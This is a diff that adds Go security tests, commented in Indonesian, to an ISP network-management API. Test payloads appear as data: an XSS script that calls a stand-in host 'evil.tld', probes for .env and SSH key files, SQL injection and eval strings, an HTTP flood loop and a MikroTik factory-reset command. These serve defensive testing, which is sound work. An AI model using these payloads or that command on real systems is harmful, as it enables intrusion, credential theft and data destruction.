@@ -1165,3 +1165,194 @@ func TestRoleBasedAccessControlAndFinance(t *testing.T) {
 		t.Fatalf("expected 403 Forbidden for non-admin accessing user management, got %d %s", wNonAdminUsers.Code, wNonAdminUsers.Body.String())
 	}
 }
+
+func TestSecurityAuditAndVirusPayloadDefense(t *testing.T) {
+	r, _ := setupTestEnv(t)
+	adminToken := getAuthToken(t, r, "192.168.100.50:1001")
+
+	// Login sebagai teknisi & bendahara untuk uji RLS
+	wTekLogin := doReq(r, "POST", "/api/v1/auth/login", map[string]string{"username": "teknisi", "password": "teknisi_admin"}, "192.168.100.51:1002")
+	var tekResp struct{ Token string `json:"token"` }
+	_ = json.Unmarshal(wTekLogin.Body.Bytes(), &tekResp)
+
+	wBendLogin := doReq(r, "POST", "/api/v1/auth/login", map[string]string{"username": "bendahara", "password": "bendahara_admin"}, "192.168.100.52:1003")
+	var bendResp struct{ Token string `json:"token"` }
+	_ = json.Unmarshal(wBendLogin.Body.Bytes(), &bendResp)
+
+	// 1. Uji Anti-XSS / Script Virus Injection di kolom judul/komentar tiket
+	xssBody, _ := json.Marshal(map[string]interface{}{
+		"title":     `<script>fetch('http://evil.tld/steal')</script>Gangguan`,
+		"priority":  "P1",
+		"device_id": "ODP-01",
+	})
+	reqXSS, _ := http.NewRequest("POST", "/api/v1/tickets", bytes.NewBuffer(xssBody))
+	reqXSS.Header.Set("Authorization", "Bearer "+adminToken)
+	reqXSS.Header.Set("Content-Type", "application/json")
+	reqXSS.RemoteAddr = "192.168.100.50:1001"
+	wXSS := httptest.NewRecorder()
+	r.ServeHTTP(wXSS, reqXSS)
+	if wXSS.Code != http.StatusCreated {
+		t.Fatalf("expected 201 for escaped ticket, got %d %s", wXSS.Code, wXSS.Body.String())
+	}
+	if strings.Contains(wXSS.Body.String(), "<script>") {
+		t.Fatalf("XSS VULNERABILITY: raw <script> tag was not escaped! body=%s", wXSS.Body.String())
+	}
+
+	// 2. Uji WAF terhadap malware / webshell path probes & query payloads
+	maliciousPaths := []string{
+		"/.env",
+		"/.ssh/id_rsa",
+		"/wp-login.php",
+		"/xmlrpc.php",
+		"/api/v1/stats?q=%3Cscript%3Ealert(1)%3C/script%3E",
+		"/api/v1/stats?q=union%20select%20password%20from%20users",
+		"/api/v1/stats?q=eval(base64_decode('xx'))",
+	}
+	for i, p := range maliciousPaths {
+		reqMal, _ := http.NewRequest("GET", p, nil)
+		reqMal.RemoteAddr = fmt.Sprintf("192.168.100.%d:5000", 150+i)
+		wMal := httptest.NewRecorder()
+		r.ServeHTTP(wMal, reqMal)
+		if wMal.Code != http.StatusForbidden {
+			t.Fatalf("WAF FAIL: malicious probe %q returned %d instead of 403", p, wMal.Code)
+		}
+	}
+
+	// 3. Uji RLS & Password Masking: teknisi melihat /customers harus mendapat pppoe_pass ter-mask
+	custBody, _ := json.Marshal(map[string]interface{}{
+		"name": "Pelanggan Test Rahasia", "pppoe_user": "rahasia1", "pppoe_pass": "SuperSecret123",
+	})
+	reqAddC, _ := http.NewRequest("POST", "/api/v1/customers", bytes.NewBuffer(custBody))
+	reqAddC.Header.Set("Authorization", "Bearer "+adminToken)
+	reqAddC.Header.Set("Content-Type", "application/json")
+	reqAddC.RemoteAddr = "192.168.100.50:1001"
+	r.ServeHTTP(httptest.NewRecorder(), reqAddC)
+
+	reqTekCust, _ := http.NewRequest("GET", "/api/v1/customers", nil)
+	reqTekCust.Header.Set("Authorization", "Bearer "+tekResp.Token)
+	reqTekCust.RemoteAddr = "192.168.100.51:1002"
+	wTekCust := httptest.NewRecorder()
+	r.ServeHTTP(wTekCust, reqTekCust)
+	if wTekCust.Code != http.StatusOK {
+		t.Fatalf("expected 200 for teknisi GET /customers, got %d", wTekCust.Code)
+	}
+	if strings.Contains(wTekCust.Body.String(), "SuperSecret123") {
+		t.Fatalf("RLS FAIL: pppoe_pass leaked in plaintext to non-admin role!")
+	}
+
+	// 4. Uji RLS: bendahara tidak boleh membaca tabel tickets
+	reqBendTick, _ := http.NewRequest("GET", "/api/v1/tickets", nil)
+	reqBendTick.Header.Set("Authorization", "Bearer "+bendResp.Token)
+	reqBendTick.RemoteAddr = "192.168.100.52:1003"
+	wBendTick := httptest.NewRecorder()
+	r.ServeHTTP(wBendTick, reqBendTick)
+	if wBendTick.Code != http.StatusForbidden {
+		t.Fatalf("RLS FAIL: bendahara should get 403 on GET /tickets, got %d", wBendTick.Code)
+	}
+
+	// 5. Uji Global Rate Limit Headers & Simulasi DDoS Flood
+	if wTekCust.Header().Get("X-RateLimit-Limit") == "" || wTekCust.Header().Get("X-RateLimit-Remaining") == "" {
+		t.Fatalf("expected X-RateLimit-* headers on API response")
+	}
+
+	// Simulasi banjir request (DDoS HTTP flood) dari satu IP penyerang sampai kena 429
+	floodIP := "192.168.100.222:6000"
+	got429 := false
+	for i := 0; i < 160; i++ {
+		reqFlood, _ := http.NewRequest("GET", "/api/v1/server-info", nil)
+		reqFlood.RemoteAddr = floodIP
+		wFlood := httptest.NewRecorder()
+		r.ServeHTTP(wFlood, reqFlood)
+		if wFlood.Code == http.StatusTooManyRequests {
+			got429 = true
+			break
+		}
+	}
+	if !got429 {
+		t.Fatalf("DDoS PROTECTION FAIL: 160 rapid requests did not trigger 429 rate limit")
+	}
+}
+
+func TestSecurityUpgradesAES_SessionDB_TerminalBlacklist(t *testing.T) {
+	r, _ := setupTestEnv(t)
+	adminToken := getAuthToken(t, r, "192.168.100.70:1001")
+
+	// 1. Uji AES-256-GCM at-rest untuk mikrotik_pass & masking GET /mikrotik/config
+	wSaveCfg := doReq(r, "POST", "/api/v1/mikrotik/config", map[string]string{
+		"host": "192.168.88.1", "port": "8728", "user": "admin", "pass": "MikroSecret99", "tls": "false",
+	}, "192.168.100.70:1001")
+	_ = wSaveCfg
+	// Note: doReq tidak pasang auth header, jadi kirim pakai req manual dengan adminToken
+	cfgBody, _ := json.Marshal(map[string]string{
+		"host": "192.168.88.1", "port": "8728", "user": "admin", "pass": "MikroSecret99", "tls": "false",
+	})
+	reqSave, _ := http.NewRequest("POST", "/api/v1/mikrotik/config", bytes.NewBuffer(cfgBody))
+	reqSave.Header.Set("Authorization", "Bearer "+adminToken)
+	reqSave.Header.Set("Content-Type", "application/json")
+	reqSave.RemoteAddr = "192.168.100.70:1001"
+	wSave := httptest.NewRecorder()
+	r.ServeHTTP(wSave, reqSave)
+	if wSave.Code != http.StatusOK {
+		t.Fatalf("expected 200 saving mikrotik config, got %d %s", wSave.Code, wSave.Body.String())
+	}
+
+	rawDBPass := GetSetting("mikrotik_pass", "")
+	if !strings.HasPrefix(rawDBPass, "enc:v1:") || strings.Contains(rawDBPass, "MikroSecret99") {
+		t.Fatalf("AT-REST FAIL: mikrotik_pass must be AES encrypted with enc:v1: prefix, got %q", rawDBPass)
+	}
+	if decryptSecret(rawDBPass) != "MikroSecret99" {
+		t.Fatalf("AES DECRYPT FAIL: expected MikroSecret99, got %q", decryptSecret(rawDBPass))
+	}
+
+	reqGetCfg, _ := http.NewRequest("GET", "/api/v1/mikrotik/config", nil)
+	reqGetCfg.Header.Set("Authorization", "Bearer "+adminToken)
+	reqGetCfg.RemoteAddr = "192.168.100.70:1001"
+	wGetCfg := httptest.NewRecorder()
+	r.ServeHTTP(wGetCfg, reqGetCfg)
+	if strings.Contains(wGetCfg.Body.String(), "MikroSecret99") {
+		t.Fatalf("CONFIG LEAK: GET /mikrotik/config exposed plaintext password!")
+	}
+
+	// 2. Uji Persistensi Session di SQLite (hapus RAM cache -> session masih valid dari DB!)
+	tokenMu.Lock()
+	delete(activeSessions, adminToken)
+	tokenMu.Unlock()
+
+	reqCheck, _ := http.NewRequest("GET", "/api/v1/auth/check", nil)
+	reqCheck.Header.Set("Authorization", "Bearer "+adminToken)
+	reqCheck.RemoteAddr = "192.168.100.70:1001"
+	wCheck := httptest.NewRecorder()
+	r.ServeHTTP(wCheck, reqCheck)
+	if wCheck.Code != http.StatusOK || !strings.Contains(wCheck.Body.String(), `"authenticated":true`) {
+		t.Fatalf("SESSION PERSISTENCE FAIL: expected token valid from SQLite after cache clear, got %d %s", wCheck.Code, wCheck.Body.String())
+	}
+
+	// 3. Uji Pemblokiran Perintah Berbahaya di Web Terminal MikroTik
+	badCmdBody, _ := json.Marshal(map[string]string{"command": "/system/reset-configuration no-defaults=yes"})
+	reqBadCmd, _ := http.NewRequest("POST", "/api/v1/mikrotik/exec", bytes.NewBuffer(badCmdBody))
+	reqBadCmd.Header.Set("Authorization", "Bearer "+adminToken)
+	reqBadCmd.Header.Set("Content-Type", "application/json")
+	reqBadCmd.RemoteAddr = "192.168.100.70:1001"
+	wBadCmd := httptest.NewRecorder()
+	r.ServeHTTP(wBadCmd, reqBadCmd)
+	if wBadCmd.Code != http.StatusForbidden {
+		t.Fatalf("TERMINAL GUARD FAIL: dangerous command should return 403, got %d %s", wBadCmd.Code, wBadCmd.Body.String())
+	}
+
+	// 4. Uji Backup Import tidak boleh menimpa admin_pass
+	impBody, _ := json.Marshal(map[string]interface{}{
+		"settings": map[string]string{"admin_pass": "hacked_pass", "noc_name": "PT Aman"},
+	})
+	reqImp, _ := http.NewRequest("POST", "/api/v1/backup/import", bytes.NewBuffer(impBody))
+	reqImp.Header.Set("Authorization", "Bearer "+adminToken)
+	reqImp.Header.Set("Content-Type", "application/json")
+	reqImp.RemoteAddr = "192.168.100.70:1001"
+	wImp := httptest.NewRecorder()
+	r.ServeHTTP(wImp, reqImp)
+	if wImp.Code != http.StatusOK {
+		t.Fatalf("expected 200 on backup import, got %d", wImp.Code)
+	}
+	if GetSetting("admin_pass", "") == "hacked_pass" {
+		t.Fatalf("BACKUP SECURITY FAIL: admin_pass was overwritten via backup import!")
+	}
+}
